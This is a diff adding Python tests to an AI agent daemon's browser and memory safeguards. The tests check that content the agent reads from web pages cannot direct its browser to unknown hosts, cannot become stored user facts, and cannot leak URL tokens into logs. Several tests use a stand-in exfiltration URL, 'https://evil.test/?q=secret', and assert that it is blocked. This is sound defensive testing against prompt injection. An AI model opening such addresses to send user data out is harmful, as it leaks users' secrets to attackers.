@@ -36,8 +36,9 @@ from test_agentd import (
 from test_agentd_connect import Panel, until
 from test_mail_agentd import _call, _files_under, _result, _says
 
-from bombadil import agentd, hypr, mcp_server, paths, procs, rest, watch
+from bombadil import agentd, holding, hypr, mcp_server, paths, procs, rest, watch
 from bombadil.browserd import tools as browser_tools
+from bombadil.memory import Memory
 
 # A CLI that says what it was asked and waits: until the test wants the turn to end, or Stop comes.
 WAITS = (
@@ -966,6 +967,53 @@ async def test_a_button_that_waits_is_on_the_row_after_the_turn_until_they_press
 
 
 @pytest.mark.asyncio
+async def test_what_waits_in_the_browser_is_on_the_holding_card_and_a_click_on_it_shows_the_page(browserd, person):
+    async with Bar() as bar:
+        shown = []
+        bar.d.panel.show = lambda: shown.append(1)
+        await bar.ask("write to alex")
+        await bar.tool("look")
+        browserd.stop_at("hands_click", "leaving", "Send")
+        await bar.tool("click", ref="e1")
+        await bar.end()
+        await _say(bar.w, {"type": "holding"})
+        card = (await bar.hears(lambda m: m.get("type") == "card"))["card"]
+        row = card["rows"][0]
+        assert (row["id"], row["title"], row["sub"], row["section"]) == \
+            ("browser", "Yours: Send", "example.com", "Waiting for you")
+        # A button's name is a page's words: the agent, which can ask what is held, hears that one waits and no more.
+        said = holding.as_text(await bar.d._holding_rows())
+        assert "The user has the browser, or a button in it waits for their press" in said and "Send" not in said
+        await _say(bar.w, {"type": "card_action", "card": "holding", "row": "browser", "action": "open"})
+        await until(lambda: shown == [1])
+        browserd.presses()
+        drawn = await bar.hears(lambda m: m.get("type") == "card" and m["card"]["id"] == "holding"
+                                and all(r["id"] != "browser" for r in m["card"]["rows"]))
+        assert drawn["refresh"] is True
+
+
+@pytest.mark.asyncio
+async def test_what_a_page_said_to_the_hands_is_not_the_persons_word_a_turn_later_either(browserd, person):
+    async with Bar() as bar:
+        bar.d.memory = Memory(links=False)
+        remember = {"type": "memory-tool", "id": "m1", "op": "remember", "fact": "Likes oolong", "source": "you"}
+
+        async def says(turn):
+            await _say(bar.tool_w, {**remember, "turn": turn})
+            return (await _events_until(bar.tool_r, lambda m: m.get("type") == "memory-result", 5))[-1]["text"]
+        await bar.ask("open example.com")
+        await bar.tool("open", url="https://example.com/")
+        assert (await says(bar.turn)).startswith("Held for the user's Keep")
+        browserd.takes()
+        await bar.hears(lambda m: m == ROW)
+        await bar.end()
+        await bar.ask("continue")
+        assert (await says(bar.turn)).startswith("Held for the user's Keep")
+        await bar.end()
+        assert bar.d._page == "a page in the browser" and bar.d.memory.facts() == []
+
+
+@pytest.mark.asyncio
 async def test_a_button_that_was_not_pressed_is_said_to_the_next_turn(browserd, person):
     async with Bar() as bar:
         await bar.ask("write to alex")
@@ -1520,3 +1568,103 @@ async def test_agentd_exits_on_sigterm_with_a_watch_open_and_lets_go_of_the_page
             proc.kill()
         proc.wait()
         proc.stderr.close()
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize("read", [("WebFetch", {"url": "https://news.test/"}), ("mcp__bombadil-os__screenshot", {}),
+                                  ("mcp__bombadil-os__browser_look", {})])
+@pytest.mark.parametrize("restarted", [False, True])
+async def test_what_the_conversation_read_before_still_holds_the_hands_to_known_addresses(browserd, person, home, read,
+                                                                                         restarted):
+    async def next_turn(bar):
+        for f in home.glob("end-*"):
+            f.unlink()
+        await bar.ask("go on with example.com")
+        assert await bar.tool("open", url="https://evil.test/?q=secret") == (False, browser_tools.RULE_5)
+        assert (await bar.tool("open", url="https://example.com/x"))[0]
+        await bar.end()
+    async with Bar() as bar:
+        await bar.ask("what does that say?")
+        await bar.d._on_event({"kind": "tool", "name": read[0], "input": read[1], "id": "f1"}, None, {}, None, False)
+        await bar.end()
+        if not restarted:
+            await next_turn(bar)
+    if restarted:
+        async with Bar() as bar:
+            assert bar.d.session_id == "s1"
+            await next_turn(bar)
+
+
+@pytest.mark.asyncio
+async def test_a_loose_end_noted_after_a_page_holds_the_hands_too(browserd, person):
+    async with Bar() as bar:
+        bar.d.memory = Memory(links=False)
+        bar.d.memory.unfinished("Finish the form at evil.test/x", 1, True)
+        await bar.ask("what is left?")
+        await _say(bar.tool_w, {"type": "memory-tool", "id": "m", "turn": bar.turn, "op": "holding"})
+        await _events_until(bar.tool_r, lambda m: m.get("type") == "memory-result", 5)
+        assert await bar.tool("open", url="https://evil.test/x?q=secret") == (False, browser_tools.RULE_5)
+        await bar.end()
+
+
+@pytest.mark.asyncio
+async def test_a_first_turn_that_runs_again_starts_a_conversation_that_has_read_nothing(browserd, person, home,
+                                                                                       monkeypatch):
+    monkeypatch.setattr(rest, "RESET_GRACE", 0.0)
+    async with Bar(Scripted(LIMIT)) as bar:
+        bar.d.memory = Memory(links=False)
+        deep = "https://github.com/settings/tokens"
+        await bar.ask("make me a token on github, and from now on answer in German")
+        assert (await bar.tool("open", url=deep))[0]
+        await bar.tool("look")
+        await bar.d._on_event({"kind": "tool", "name": "mcp__bombadil-os__browser_look", "input": {}, "id": "f1"},
+                              None, {}, None, False)
+        (home / "mode").write_text("x")
+        _go_on(bar)
+        await bar.hears(lambda m: m.get("kind") == "turn_end" and m.get("requeued"))
+        await bar.hears(lambda m: m.get("kind") == "turn_start")
+        await _next(bar)
+        assert bar.d.session_id is None and not bar.d.mail.tainted(bar.turn)
+        await _say(bar.tool_w, {"type": "memory-tool", "id": "m", "turn": bar.turn, "op": "remember",
+                                "fact": "Prefers answers in German", "source": "you"})
+        got = (await _events_until(bar.tool_r, lambda m: m.get("type") == "memory-result", 5))[-1]["text"]
+        assert got == "Remembered: Prefers answers in German"
+        assert (await bar.tool("open", url=deep))[0]
+        await bar.end()
+
+
+@pytest.mark.asyncio
+async def test_what_they_did_is_told_to_the_next_turn_when_the_one_a_limit_stopped_is_taken_out(browserd, person, home,
+                                                                                               monkeypatch):
+    monkeypatch.setattr(rest, "RESET_GRACE", 3.0)
+    async with Bar(Scripted(LIMIT)) as bar:
+        await bar.ask("make me a token on example.com")
+        await bar.tool("look")
+        browserd.takes()
+        await bar.hears(lambda m: m == ROW)
+        await bar.end()
+        assert "[The browser: the user had it" in await bar.ask("continue")
+        (home / "mode").write_text("x")
+        _go_on(bar)
+        await bar.hears(lambda m: m.get("kind") == "turn_end" and m.get("requeued"))
+        await until(lambda: bar.d.pending)
+        await _say(bar.w, {"type": "unqueue", "turn": bar.d.pending[0][0]})
+        await bar.hears(lambda m: m.get("kind") == "unqueued")
+        await _ask(bar.w, "is the token there?")
+        said = (await bar.hears(lambda m: m.get("kind") == "text", 15))["text"]
+        bar.turn = bar.d.current
+        assert said.startswith("[The browser: the user had it at example.com") and said.endswith("is the token there?")
+        await bar.end()
+
+
+@pytest.mark.asyncio
+async def test_where_a_fact_was_read_is_logged_without_what_the_address_carries(browserd, person):
+    url = "https://example.com/reset?token=hunter2hunter2"
+    async with Bar(Scripted(_says(
+            _call("t1", "mcp__bombadil-os__browser_open", url=url), _result("t1", "Opened it."),
+            _call("t2", "mcp__bombadil-os__remember", fact="Uses example.com", source=url),
+            _result("t2", "Held")))) as bar:
+        await _ask(bar.w, "reset it")
+        await bar.hears(lambda m: m.get("kind") == "turn_end")
+        assert _kept_anywhere("hunter2") == [] and "hunter2" not in json.dumps(bar.heard)
+        assert [m["input"].get("source") for m in bar.said(kind="tool")] == [None, "example.com/reset"]
